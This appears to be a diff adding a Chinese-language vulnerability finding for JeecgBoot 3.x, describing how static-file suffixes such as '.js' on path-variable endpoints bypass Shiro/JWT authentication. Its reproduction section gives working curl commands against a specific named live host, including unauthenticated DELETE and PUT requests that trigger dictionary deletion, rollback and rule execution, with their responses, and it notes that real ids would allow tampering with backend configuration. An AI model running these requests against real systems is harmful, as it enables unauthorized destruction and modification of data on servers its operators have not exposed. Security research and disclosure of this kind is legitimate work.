@@ -1,0 +1,41 @@
+## 根因
+JeecgBoot 3.x 的 ShiroConfig 把静态资源后缀整段设为 anon（出厂默认）：
+  /**/*.js  /**/*.css  /**/*.html  /**/*.png  /**/*.jpg  /**/*.gif  /**/*.ico
+  /**/*.svg /**/*.pdf  /**/*.woff /**/*.woff2 /**/*.ttf   → anon
+而 JwtFilter 只对未命中这些模式的路径生效。因此任意以这些后缀结尾的 URL 都不会被要求 token。
+.htm/.txt/.json/.xml/.JS（大写）不在名单 → 仍 401。
+
+## 关键限制：Spring Boot 3 没有后缀模式匹配
+Spring Framework 6 移除了 useSuffixPatternMatch，/sys/user/list.js 不会再映射到 /sys/user/list。
+所以只有 **最后一段是路径变量** 的端点能被真正命中（变量值带上 .js 后缀），例如：
+  /sys/thirdLogin/getLoginUser/{token}/{thirdType}/{tenantId}   → tenantId="0.js"
+  /sys/thirdLogin/render/{type}                                  → type="gitee.js"（即使有 anon 修复也能命中）
+  /sys/dict/getDictText/{dictCode}/{key}
+  /sys/dict/loadDict/{dictCode} / getDictItems/{dictCode}        → 过鉴权但被 Sign 校验拦
+  /sys/role/datarule/{permissionId}/{roleId}
+  /sys/dict/deletePhysic/{id} (DELETE)  /sys/dict/back/{id} (PUT) /sys/fillRule/executeRuleByCode/{ruleCode} (PUT)
+固定路径的 POST/PUT（如 /sys/thirdLogin/user/create）无法用后缀绕过（回 200/126「路径不存在」）。
+分号矩阵（;x=.js）在一律 400；双斜杠、./ 归一化无效。
+
+## 复现（零凭据）
+H=https://admin.dkfvtg.cn; P=/jeecgboot
+# 基线
+curl -sk --noproxy '*' -o /dev/null -w '%{http_code} %{size_download}\n' "$H$P/sys/user/list"            # 401 93
+# 过滤器绕过
+curl -sk --noproxy '*' -o /dev/null -w '%{http_code} %{size_download}\n' "$H$P/sys/user/list.js"         # 200 126 路径不存在
+# 控制器已触达
+curl -sk --noproxy '*' "$H$P/sys/thirdLogin/getLoginUser/abc/qq/0.js"    # 401/98 token非法无效!（非 token为空!）
+# 未授权写（本行用不存在 id，勿用真实 id）
+curl -sk --noproxy '*' -X DELETE "$H$P/sys/dict/deletePhysic/qaX.js"     # 200 {"message":"删除成功!"}
+curl -sk --noproxy '*' -X PUT -H 'Content-Type: application/json' -d '{}' "$H$P/sys/dict/back/qaX.js"  # 200 操作成功!
+curl -sk --noproxy '*' -X PUT -H 'Content-Type: application/json' -d '{}' "$H$P/sys/fillRule/executeRuleByCode/qaX.js" # 200 code=200
+
+## 判据
+- 同一请求加/不加静态后缀，响应从 401/93B「token为空!」翻为 200（MVC 文案或业务文案）→ 过滤器被绕过；
+- 响应出现控制器级文案（如「token非法无效!」「未找到权限配置信息」「删除成功!」）→ 真正进入了业务代码。
+- 变量值带 .js 可能改变业务语义（dictCode/key 会查不到），需挑对后缀参数不敏感或只做删除/回滚这类按 id 操作的叶。
+
+## 影响与边界
+- 已证未授权执行 sys_dict 物理删除/回滚写逻辑（用不存在 id，0 行受影响）；拿到真实字典 id 即可删改后台字典配置。
+- /sys/fillRule/executeRuleByCode/{ruleCode} 是按 ruleCode 装载执行规则的 sink，拿到合法 ruleCode 可能形成代码执行（需另证）。
+- 未取得后台会话；无数据回显的叶（getDictText 回 null、datarule 回未找到）不构成数据泄露。
